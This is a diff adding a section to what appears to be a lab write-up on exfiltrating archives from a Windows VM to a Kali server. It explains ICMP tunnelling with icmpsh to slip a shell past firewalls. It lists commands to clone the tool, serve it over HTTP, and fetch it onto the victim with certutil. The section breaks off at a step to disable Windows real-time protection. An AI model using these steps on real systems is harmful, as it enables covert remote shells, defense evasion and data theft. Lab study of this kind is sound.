@@ -480,4 +480,35 @@ Step 3. Exfiltrate one of your archives from the Windows VM to your Kali server 
 
 Step 4. Decompress the exfiltrated archive and verify the contents are readable by showing the contents of 1 file
 
+### Method 1: ICMP Exfiltration with `icmpsh`
+#### Concept:
+#### ICMP (ping) has an optional data field. `icmpsh` hides shell traffic inside ICMP echo request/reply payloads. The Windows slave sends echo requests to Kali, and Kali answers with echo replies that carry the commands I typed. Because most firewalls allow outbound ping, this slips a shell out of a network that blocks normal TCP reverse shells. `icmpsh` gives us an interactive `cmd.exe` shell; it has no file-copy command of its own, so we convert the file to text and carry it through the shell.
 
+1. Get the Windows binary onto the VM
+* On Kali, clone the official repo. It already contains the compiled slave `icmpsh.exe` plus the Python master `icmpsh_m.py`
+* The commands:
+```
+cd ~
+```
+
+```
+git clone https://github.com/bdamele/icmpsh.git
+```
+
+```
+cd icmpsh
+```
+
+* Host the folder with Python's built-in web server so the Windows VM can pull the binary:
+```
+python3 -m http.server 80
+```
+
+* On the Windows 10 VM, open a non-admin command prompt and download the slave with `certutil`.
+* Command:
+
+```
+certutil -urlcache -split -f http://10.0.17.25/icmpsh.exe icmpsh.exe
+```
+
+2. Ensure Real-Time Protections is off in Windows Security
